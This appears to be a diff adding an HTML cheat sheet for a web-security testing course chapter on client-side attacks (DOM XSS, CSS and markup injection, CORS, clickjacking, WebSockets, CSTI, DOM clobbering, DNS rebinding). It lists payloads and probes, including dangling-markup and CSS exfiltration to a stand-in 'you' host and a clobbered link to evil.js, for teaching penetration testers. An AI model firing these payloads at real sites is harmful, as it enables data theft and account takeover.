@@ -1,0 +1,208 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Chapter 11 · Client-side — Cheat Sheet</title>
+<link rel="stylesheet" href="../assets/course.css">
+<style>
+  .cheat-grid { font-size: .92rem; }
+  .cheat-grid td { vertical-align: top; }
+  .cheat-grid td:first-child { white-space: nowrap; font-weight: 700; }
+  .tells td code { font-size: .82rem; }
+  .rules li { margin-bottom: .35rem; }
+  @media print {
+    .no-print { display: none !important; }
+    body { font-size: 10.5pt; }
+    h2 { page-break-after: avoid; }
+    table, .panel, .method { page-break-inside: avoid; }
+  }
+</style>
+</head>
+<body>
+<main>
+
+<nav class="topnav no-print">
+  <a href="../index.html">WSTG course</a>
+  <span>›</span><a href="../lessons/11-client-side/index.html">Ch 11 · Client-side</a>
+  <span>›</span><span>Cheat sheet</span>
+  <span class="spacer"></span>
+  <a href="../reference/interview-bank.html">Interview bank</a>
+  <a href="../reference/wstg-map.html">WSTG map</a>
+</nav>
+
+<p class="kicker">Chapter 11 · Client-side · WSTG-CLNT-01 → 20</p>
+<h1>Client-side — cheat sheet</h1>
+<p class="subtitle">All nine lessons on one page. Print it, keep it next to the keyboard.</p>
+
+<h2><span class="num">01</span>The client-side testing flow</h2>
+<p class="muted" style="margin-top:-.3rem;">One question runs through the chapter: <b>can my data become code, read someone else's data, or reach something the origin model should protect?</b> (Reflected/stored XSS live in the Injection chapter — here it's the DOM.)</p>
+<pre><code><span class="c"># 1. DOM XSS — seed a canary into every source, watch the live DOM for the sink</span>
+http://localhost:3000/#/search?q=&lt;iframe src="javascript:alert(`xss`)"&gt;   <span class="c"># Juice Shop trusted-HTML sink</span>
+curl.exe -s http://localhost:3000/main.js | Select-String "innerHTML","bypassSecurityTrust","eval","document.write"
+
+<span class="c"># 2. Markup/CSS/redirect without a script tag</span>
+&lt;img src='http://you:9001/c?                                   <span class="c"># dangling markup steals the token after it</span>
+input[name=csrf][value^="a"]{background:url(//you/a)}          <span class="c"># CSS exfil, one char at a time</span>
+http://victim/#javascript:alert(document.cookie)              <span class="c"># client-side redirect → XSS</span>
+
+<span class="c"># 3. CSPT / resource manipulation — steer the app's own request</span>
+http://localhost:8080/notes.html#../profile                   <span class="c"># /api/notes/&lt;id&gt; → GET /api/profile</span>
+
+<span class="c"># 4. CORS — reflect an attacker origin with credentials?</span>
+curl.exe -s -D - -o NUL -H "Origin: https://attacker.example" http://localhost:3000/rest/user/whoami
+curl.exe -s -D - -o NUL -H "Origin: null" http://localhost:7000/
+
+<span class="c"># 5. Framing / tab — can it be framed? does a _blank link keep the opener?</span>
+curl.exe -I http://localhost:3000 | Select-String "X-Frame-Options","Content-Security-Policy"
+
+<span class="c"># 6. Async channels — CSWSH (browser!), postMessage origin, SSE CRLF injection</span>
+wscat -c wss://target/ws -o https://attacker.example -H "Cookie: session=SID"   <span class="c"># proves endpoint, NOT CSWSH</span>
+curl.exe -N -H "Accept: text/event-stream" -H "Cookie: session=SID" https://target/api/stream
+
+<span class="c"># 7. Storage &amp; XSSI</span>
+for(let i=0;i&lt;localStorage.length;i++)console.log(localStorage.key(i),localStorage.getItem(localStorage.key(i)))
+
+<span class="c"># 8. CSTI &amp; DOM clobbering</span>
+{{constructor.constructor('alert(document.domain)')()}}        <span class="c"># AngularJS 1.6+</span>
+&lt;a id=config&gt;&lt;a id=config name=url href="//you/evil.js"&gt;       <span class="c"># clobber window.config.url</span>
+
+<span class="c"># 9. XS-Leaks / service workers / DNS rebinding</span>
+navigator.serviceWorker.getRegistrations().then(rs=&gt;rs.forEach(r=&gt;console.log(r.scope,r.active&amp;&amp;r.active.scriptURL)))
+curl.exe -i -H "Host: rebind.attacker.example:8080" http://127.0.0.1:8080/api/status   <span class="c"># Host-header check</span></code></pre>
+<p class="muted"><b>Golden discipline:</b> a marker reaching a sink, a header you read, a redirect you saw, or a socket that connected is <em>nothing</em> until you confirm it — <code>alert(document.domain)</code> in the target origin, the victim's data in your listener, the browser landing on your origin, the CSWSH proven from a <em>browser</em>. CSP/<code>SameSite</code>/a browser quirk blocking a PoC is a mitigation to note, not a reason to call it safe.</p>
+
+<h2><span class="num">02</span>The nine lessons</h2>
+<table class="cheat-grid">
+  <thead><tr><th>Lesson</th><th>Covers</th><th>Key moves &amp; tells</th></tr></thead>
+  <tbody>
+    <tr>
+      <td><a href="../lessons/11-client-side/0001-dom-based-xss-javascript-execution.html">11.1</a><br><span class="muted" style="font-weight:400;">CLNT-01/02</span></td>
+      <td>DOM XSS &amp; JavaScript execution</td>
+      <td>Source (<code>location.*</code>, <code>postMessage</code>, storage) → sink (<code>innerHTML</code>, <code>document.write</code>, <code>eval</code>, <code>bypassSecurityTrustHtml</code>). Seed a canary (DOM Invader), breakpoint the sink, tailor to context. <code>&lt;script&gt;</code> via innerHTML won't run — use <code>onerror</code>/iframe. CSP blocks PoC ≠ fixed.</td>
+    </tr>
+    <tr>
+      <td><a href="../lessons/11-client-side/0002-html-css-injection-client-side-redirects.html">11.2</a><br><span class="muted" style="font-weight:400;">CLNT-03/05/04</span></td>
+      <td>HTML/CSS injection, client-side redirect</td>
+      <td>Injection without script: dangling markup (<code>&lt;img src='//you/?</code>), <code>&lt;base&gt;</code> re-point, same-origin <code>&lt;form&gt;</code> (HTMLi2ATO). CSS attribute-selector exfil (<code>[value^="a"]{background:url()}</code>). Redirect → phishing / <code>javascript:</code> XSS / allow-list bypass.</td>
+    </tr>
+    <tr>
+      <td><a href="../lessons/11-client-side/0003-resource-manipulation-client-side-path-traversal.html">11.3</a><br><span class="muted" style="font-weight:400;">CLNT-06/17</span></td>
+      <td>Resource manipulation &amp; CSPT</td>
+      <td>Control a <code>src</code>/<code>fetch</code> URL → remote script = XSS. CSPT: <code>../</code> in a request path re-aims the app's own request → CSPT2CSRF (bypasses <code>SameSite</code>+token) / CSPT2XSS. Browser collapses <code>../</code> &amp; <code>%2e%2e/</code>, not <code>%2f</code>; <code>encodeURIComponent("..")</code> unchanged.</td>
+    </tr>
+    <tr>
+      <td><a href="../lessons/11-client-side/0004-cross-origin-resource-sharing.html">11.4</a><br><span class="muted" style="font-weight:400;">CLNT-07</span></td>
+      <td>CORS</td>
+      <td>Server declares, browser enforces. Reflected <code>Origin</code> + <code>ACAC:true</code> = read victim data; allow-listed <code>null</code> (sandboxed iframe); <code>*</code> only safe on public creds-free data. <code>*</code>+credentials impossible. Partial-match allow-list (<code>example.com.attacker.com</code>); check <code>Vary: Origin</code>. Prove with a credentialed <code>fetch</code>.</td>
+    </tr>
+    <tr>
+      <td><a href="../lessons/11-client-side/0005-clickjacking-reverse-tabnabbing.html">11.5</a><br><span class="muted" style="font-weight:400;">CLNT-08/13</span></td>
+      <td>Clickjacking &amp; reverse tabnabbing</td>
+      <td>Frames? then overlay a decoy; <code>sandbox</code> kills JS frame-busting; bypasses CSRF tokens (real page). DoubleClickjacking defeats framing headers (top-level). Defences: <code>frame-ancestors</code>/<code>X-Frame-Options</code>. Tabnabbing: <code>target=_blank</code> sans <code>rel=noopener</code> → <code>window.opener.location</code>.</td>
+    </tr>
+    <tr>
+      <td><a href="../lessons/11-client-side/0006-websockets-web-messaging-server-sent-events.html">11.6</a><br><span class="muted" style="font-weight:400;">CLNT-09/10/20</span></td>
+      <td>WebSockets, web messaging, SSE</td>
+      <td>WS: handshake must validate <code>Origin</code> (CSWSH — prove in a <em>browser</em>, not wscat) + per-frame authz. postMessage: check <code>event.origin</code> (full origin, not substring) <em>and</em> treat <code>event.data</code> untrusted. SSE: cross-origin read, per-event authz, <code>Last-Event-ID</code> replay, CRLF event injection.</td>
+    </tr>
+    <tr>
+      <td><a href="../lessons/11-client-side/0007-browser-storage-script-inclusion.html">11.7</a><br><span class="muted" style="font-weight:400;">CLNT-11/12</span></td>
+      <td>Browser storage &amp; XSSI</td>
+      <td>Dump <code>localStorage</code>/<code>sessionStorage</code>/IndexedDB/cookies/<code>window.*</code>; JWT in storage = XSS→token theft (no <code>HttpOnly</code>); token surviving logout. XSSI: SOP skips <code>&lt;script src&gt;</code> — include a dynamic JS endpoint, read a global / override a fn / CSV / prototype chain. <code>SameSite=Lax</code> often stops the PoC, not the flaw.</td>
+    </tr>
+    <tr>
+      <td><a href="../lessons/11-client-side/0008-client-side-template-injection-dom-clobbering.html">11.8</a><br><span class="muted" style="font-weight:400;">CLNT-14/15</span></td>
+      <td>CSTI &amp; DOM clobbering</td>
+      <td>CSTI: fingerprint engine, <code>{{7*7}}</code>→49, escape (<code>constructor.constructor('alert(1)')()</code> on AngularJS 1.6+; <code>v-html</code>/<code>x-html</code>/<code>bypassSecurityTrust</code>). DOM clobbering: named access — inject <code>id</code>/<code>name</code> to clobber an undefined global into a sink; HTML only, beats sanitizers that keep <code>id</code>.</td>
+    </tr>
+    <tr>
+      <td><a href="../lessons/11-client-side/0009-xs-leaks-service-workers-dns-rebinding.html">11.9</a><br><span class="muted" style="font-weight:400;">CLNT-16/18/19</span></td>
+      <td>XS-Leaks, service workers, DNS rebinding</td>
+      <td>XS-Leaks: side-channel oracle (load/error, <code>window.length</code>, redirect via CSP, timing); defences COOP/CORP/Fetch-Metadata/<code>SameSite</code>. SW: intercepts all requests, persists past the XSS; audit scope/<code>importScripts</code>/cache. Rebinding: host→internal IP; defence = <code>Host</code> validation + auth.</td>
+    </tr>
+  </tbody>
+</table>
+
+<h2><span class="num">03</span>The Methodology card <span class="muted" style="font-weight:400;font-size:.8em;">— the standing structure for every vuln</span></h2>
+<div class="method">
+  <div class="mhead">Walk this top to bottom on every test, in every chapter</div>
+  <div class="mrow first"><div class="mnum">1</div><div class="mtext"><b>Test objective</b>What are you actually looking for — which source reaches which sink/request/origin?</div></div>
+  <div class="mrow"><div class="mnum">2</div><div class="mtext"><b>Where it lives / identifiers</b>DOM sources &amp; sinks, resource/request URLs, CORS &amp; framing headers, <code>postMessage</code>/<code>EventSource</code>/<code>WebSocket</code>, client stores, framework tells, service workers, local services.</div></div>
+  <div class="mrow"><div class="mnum">3</div><div class="mtext"><b>First test case</b>Seed a canary / math probe / foreign origin / two-state diff — the single cheapest detection step for that bug.</div></div>
+  <div class="mrow"><div class="mnum">4</div><div class="mtext"><b>If no signal → escalate</b>Context-specific payloads, encoding ladders, alternate sources, allow-list bypasses, framework escapes, rebinding.</div></div>
+  <div class="mrow"><div class="mnum">5</div><div class="mtext"><b>Confirm it's real</b><code>alert(document.domain)</code> in the target origin · victim data in your listener · browser lands on your origin · CSWSH from a browser. Capture the trigger + effect.</div></div>
+  <div class="mrow"><div class="mnum">6</div><div class="mtext"><b>False positives / red herrings</b>Auto-escaped reflection · sanitized data · ignored field · <code>SameSite</code>/third-party-cookie/CSP blocking the PoC (not the flaw) · browser-specific negatives are inconclusive.</div></div>
+  <div class="mrow stop"><div class="mnum">7</div><div class="mtext"><b>When to stop → "not applicable"</b>Safe sinks only, exact-origin allow-lists, framing + opener controls, per-message authz, no client secrets, <code>Host</code> validation — all paths covered, every negative confirmed.</div></div>
+  <div class="mrow impact"><div class="mnum">8</div><div class="mtext"><b>Business impact</b>Session/account takeover (XSS, token theft), cross-origin data breach (CORS/XSSI/XS-Leaks), unauthorized actions (clickjacking, CSPT2CSRF), internal compromise (DNS rebinding), persistent control (service worker).</div></div>
+</div>
+
+<h2><span class="num">04</span>DOM sources &amp; sinks <span class="muted" style="font-weight:400;font-size:.8em;">— the source→sink map</span></h2>
+<table class="tells">
+  <tbody>
+    <tr><td><b>Sources</b></td><td><code>location.search</code> / <code>.hash</code> / <code>.href</code></td>
+        <td><b>Sinks (markup)</b></td><td><code>innerHTML</code>, <code>outerHTML</code>, <code>document.write</code></td></tr>
+    <tr><td></td><td><code>document.URL</code> / <code>.referrer</code></td>
+        <td><b>Sinks (code)</b></td><td><code>eval</code>, <code>Function()</code>, <code>setTimeout("…")</code></td></tr>
+    <tr><td></td><td><code>window.name</code>, <code>postMessage</code> <code>event.data</code></td>
+        <td><b>Sinks (framework)</b></td><td><code>bypassSecurityTrustHtml</code>, <code>v-html</code>, <code>dangerouslySetInnerHTML</code></td></tr>
+    <tr><td></td><td><code>localStorage</code> / API value read back</td>
+        <td><b>Safe sinks</b></td><td><code>textContent</code>, <code>setAttribute</code>, DOMPurify first</td></tr>
+  </tbody>
+</table>
+
+<h2><span class="num">05</span>Tells at a glance <span class="muted" style="font-weight:400;font-size:.8em;">— CORS, framing, async</span></h2>
+<table class="tells">
+  <tbody>
+    <tr><td><b>CORS vuln</b></td><td><code>ACAO</code> reflects Origin + <code>ACAC: true</code></td>
+        <td><b>CORS vuln</b></td><td><code>ACAO: null</code> + <code>ACAC: true</code> (sandbox iframe)</td></tr>
+    <tr><td><b>CORS note</b></td><td><code>ACAO: *</code> impossible with credentials</td>
+        <td><b>CORS fix</b></td><td>exact allow-list, no reflect, <code>Vary: Origin</code></td></tr>
+    <tr><td><b>Framing fix</b></td><td><code>frame-ancestors 'none'</code> / <code>X-Frame-Options</code></td>
+        <td><b>Tabnabbing fix</b></td><td><code>rel="noopener noreferrer"</code> on <code>_blank</code></td></tr>
+    <tr><td><b>CSWSH</b></td><td>handshake ignores <code>Origin</code> (cookie-auth)</td>
+        <td><b>postMessage</b></td><td>check full <code>event.origin</code>; data stays untrusted</td></tr>
+    <tr><td><b>XS-Leaks fix</b></td><td><code>COOP</code>/<code>CORP: same-origin</code>, Fetch Metadata</td>
+        <td><b>Rebinding fix</b></td><td><code>Host</code> validation + auth on local services</td></tr>
+  </tbody>
+</table>
+
+<h2><span class="num">06</span>Your toolkit — quick reference</h2>
+<table class="cheat-grid">
+  <thead><tr><th>Tool</th><th>Does</th><th>Typical use</th></tr></thead>
+  <tbody>
+    <tr><td>DOM Invader (Burp)</td><td>seed canary into sources, report sinks reached</td><td>DOM XSS, web messages, DOM clobbering</td></tr>
+    <tr><td>Browser DevTools</td><td>breakpoints on sinks, Application/Storage, WS &amp; EventStream tabs, Network</td><td>every lesson — the primary client-side tool</td></tr>
+    <tr><td>curl.exe</td><td>send <code>Origin</code>/<code>Host</code>/<code>Sec-Fetch-*</code>, read headers, SSE (<code>-N</code>)</td><td>CORS, framing, XS-Leak defences, rebinding, SSE</td></tr>
+    <tr><td>Burp Clickbandit</td><td>record a clickjacking PoC</td><td>clickjacking artifact</td></tr>
+    <tr><td>wscat / websocat</td><td>WebSocket CLI — replay/fuzz frames, set Origin</td><td>WS protocol testing (not CSWSH proof)</td></tr>
+    <tr><td>ZAP</td><td>WebSocket tab replay/fuzz, CORS/CSP checks</td><td>WS, headers</td></tr>
+    <tr><td>python3 -m http.server + nc</td><td>serve PoC pages, catch exfiltration</td><td>HTML/CSS inj, CSPT, CORS, XSSI, clobbering</td></tr>
+    <tr><td>DOMPurify / Retire.js</td><td>sanitizer behaviour / outdated libs</td><td>CSTI, DOM clobbering review</td></tr>
+    <tr><td>Singularity / rbndr</td><td>DNS rebinding service</td><td>DNS rebinding demo (in-scope only)</td></tr>
+    <tr><td>XSinator</td><td>which XS-Leak techniques the browser allows</td><td>XS-Leaks</td></tr>
+  </tbody>
+</table>
+
+<h2><span class="num">07</span>Golden rules</h2>
+<ol class="rules">
+  <li><b>Reaching a sink isn't the finding</b> — execution in the target origin is. Prove it with <code>alert(document.domain)</code>, and report the injection even if CSP blocks the PoC (11.1).</li>
+  <li><b>Injection without a script tag still bites</b> — dangling markup, a <code>&lt;base&gt;</code>, a same-origin form, or CSS selectors steal data with no JavaScript (11.2).</li>
+  <li><b>Whose URL is it?</b> — if you control a <code>src</code>/<code>fetch</code> target you get XSS; if you control a request <em>path</em>, <code>../</code> re-aims the app's own authenticated request past <code>SameSite</code> and CSRF tokens (11.3).</li>
+  <li><b>The server declares CORS, the browser enforces it</b> — reflected origin + credentials, or allow-listed <code>null</code>, is a read of victim data; <code>*</code> can't carry credentials; prove it with a real <code>fetch</code> (11.4).</li>
+  <li><b>Framing headers protect framing, not one-click actions</b> — if it frames, hijack a sensitive click; <code>sandbox</code> defeats JS frame-busting; DoubleClickjacking goes top-level (11.5).</li>
+  <li><b>Every async channel: verify the peer, distrust the payload</b> — validate <code>Origin</code>/<code>event.origin</code> exactly, authorize every frame/event, and send incoming data to safe sinks (11.6).</li>
+  <li><b>Client storage is exposed storage</b> — a token readable by JS is one XSS from theft; XSSI leaks a dynamic endpoint cross-origin because SOP skips <code>&lt;script src&gt;</code> (11.7).</li>
+  <li><b>Allowed input can still become code</b> — CSTI runs through the template engine (defeats HTML/JS filters); DOM clobbering needs only <code>id</code>/<code>name</code> a sanitizer kept (11.8).</li>
+  <li><b>The origin model can be inferred around, owned, or crossed</b> — XS-Leaks read a side channel, a service worker persists past the fix, DNS rebinding reaches <code>localhost</code>; a browser-specific negative is inconclusive (11.9).</li>
+  <li><b>Note the mitigation, don't mistake it for a fix</b> — <code>SameSite</code>, third-party-cookie blocking, a CSP, or a browser prompt can stop a PoC while the underlying flaw remains.</li>
+</ol>
+
+<div class="next no-print">
+  <a href="../lessons/11-client-side/0009-xs-leaks-service-workers-dns-rebinding.html">← 11.9 · XS-Leaks, service workers &amp; DNS rebinding</a>
+  <span class="muted">Chapter 11 complete · Next: Chapter 12 · API Testing</span>
+</div>
+
+</main>
+</body>
+</html>
